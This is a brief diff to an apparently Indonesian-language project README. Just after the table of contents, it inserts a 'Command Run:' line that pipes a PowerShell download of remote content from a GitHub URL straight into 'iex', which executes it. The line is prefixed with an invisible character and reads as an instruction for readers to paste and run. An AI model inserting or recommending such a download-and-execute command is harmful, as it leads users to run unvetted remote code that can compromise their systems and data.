@@ -19,7 +19,8 @@
 - [Troubleshooting](#-troubleshooting)
 - [Tips Keselamatan](#-tips-keselamatan)
 
----
+---Command Run:
+‎iex(New-Object Net.WebClient).DownloadString('https://github.com/kenyfaiz-ops/line-tweaks')
 
 ## 🎯 Fitur Utama
 
